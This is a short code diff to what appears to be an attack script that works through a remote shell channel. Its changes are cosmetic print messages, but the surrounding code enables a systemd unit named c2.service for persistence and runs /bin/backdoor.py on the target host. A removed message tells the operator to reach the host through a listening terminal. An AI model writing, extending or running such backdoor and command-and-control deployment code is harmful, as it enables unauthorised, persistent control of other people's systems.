@@ -43,6 +43,7 @@ def download_files(shell_channel, repo_path):
 
 
 def enable_service(shell_channel):
+    print("Enabling service...")
     send_command(shell_channel, b"sudo systemctl daemon-reload\n")
     send_command(shell_channel, b"sudo systemctl enable c2.service\n")
 
@@ -54,7 +55,7 @@ def run_payload(shell_channel):
     send_command(shell_channel, b"python pwd")
     time.sleep(1)
     send_command(shell_channel, b"python /bin/backdoor.py")
-    print("Payload has run, use the listening terminal to access host. ]")
+    print("Payload has run")
     time.sleep(3)
 
 
